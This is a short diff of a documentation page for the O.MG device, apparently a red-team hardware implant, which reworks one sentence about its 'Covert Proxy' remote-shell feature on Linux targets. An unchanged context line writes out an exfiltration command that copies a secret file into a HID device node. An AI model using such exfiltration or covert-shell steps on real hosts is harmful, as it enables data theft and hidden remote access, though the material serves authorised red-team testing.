@@ -4,7 +4,7 @@ If your target is a Linux host, after configuration of the HIDX settings, exfilt
 - `cat secret-file.txt > /dev/hidraw3`
 
 ## Linux: Covert Proxy ##
-A remote shell like experience can be achieved using the O.MGs Covert Proxy method, after the configuration of HIDX settings and the setup of a listening host.
+A remote shell like experience can be achieved using the O.MGs Covert Proxy method, after the correct [`configuration of HIDX settings and the setup of the listening host`](https://github.com/O-MG/O.MG-Firmware/wiki/Elite-Early-Access#configure-hidx-for-proxy).
 #### Identifying the endpoint ####
 
 After plugging in your OMG Device you must identify the HID Endpoint to use. Setting a specific VID/PID can help with this identification and can be used to automate the process. These instructions demonstrate how to manually identify the device.
